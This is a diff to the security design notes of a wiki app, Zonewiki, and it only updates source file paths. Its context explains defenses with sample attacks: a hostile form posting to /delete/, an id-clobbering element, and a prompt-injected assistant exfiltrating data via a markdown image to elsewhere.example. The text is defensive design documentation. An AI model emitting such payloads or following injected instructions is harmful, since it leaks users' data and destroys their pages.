@@ -667,7 +667,7 @@ This holds in the editor's and search's previews too, which insert rendered HTML
 
 ### No form in a page posts to Zonewiki
 
-A form in a page is defused (`defuseHTML` in `go/markdown.go`).
+A form in a page is defused (`defuseHTML` in `go/internal/render/markdown.go`).
 A post from it to Zonewiki is same-origin, so the Origin check lets it through.
 One click on a page another user wrote, or an assistant that read a prompt injection, would then delete or overwrite the viewer's pages: `<form method=post action="/delete/…">`, or a `<button formaction=…>` or `<button form=…>` borrowing one of Zonewiki's own forms.
 
@@ -729,7 +729,7 @@ So a `<style>` there shows as text (`Env.NoStyle`, `renderNotes`); inline `style
 Zonewiki's scripts find their elements by id (`getElementById`), and the browser makes globals of names (`window.katex`).
 So an element in a page that came first with one of Zonewiki's ids would stand in for Zonewiki's: a `<data id="task-edit-id" value="…">` would aim the task dialog's save at another task.
 
-So in a page's raw HTML, and in task descriptions and comments, every `id` and `name` gets `user-content-` in front (`idRE` in `go/markdown.go`).
+So in a page's raw HTML, and in task descriptions and comments, every `id` and `name` gets `user-content-` in front (`idRE` in `go/internal/render/markdown.go`).
 That holds wherever the name stands on its own before `=` (after HTML's whitespace, a `/` or a quote), so not `?id=` in a URL or `data-id=`, as `ping` is found.
 A diagram's labels have none (A diagram makes no form either, above).
 A `#link` to one finds it all the same (`hashTarget` in `js/util.js`).
@@ -752,7 +752,7 @@ An image, frame, stylesheet or font on another host is a request whose address t
 An assistant that read a prompt injection writes `![](https://elsewhere.example/?<what it read>)`, and the reader's browser delivers it on opening the page.
 A frame from elsewhere can show a sign-in form that isn't Zonewiki's.
 
-- **A markdown image on another host is shown as a link to it** (`blockedImage` in `go/markdown.go`: `<a class="external-image">` with the alt text, or the address), not as a broken image.
+- **A markdown image on another host is shown as a link to it** (`blockedImage` in `go/internal/render/markdown.go`: `<a class="external-image">` with the alt text, or the address), not as a broken image.
   Raw HTML naming another host is just not loaded.
 - **Inline styles stay** (a page's own `style=`, KaTeX's, Mermaid's): a `url()` in one is an image, so under `img-src`.
 - **`<link>` in a page's raw HTML shows as text** (`defusedTagRE`): `rel=dns-prefetch` makes the browser look a host name up, which no policy stops.
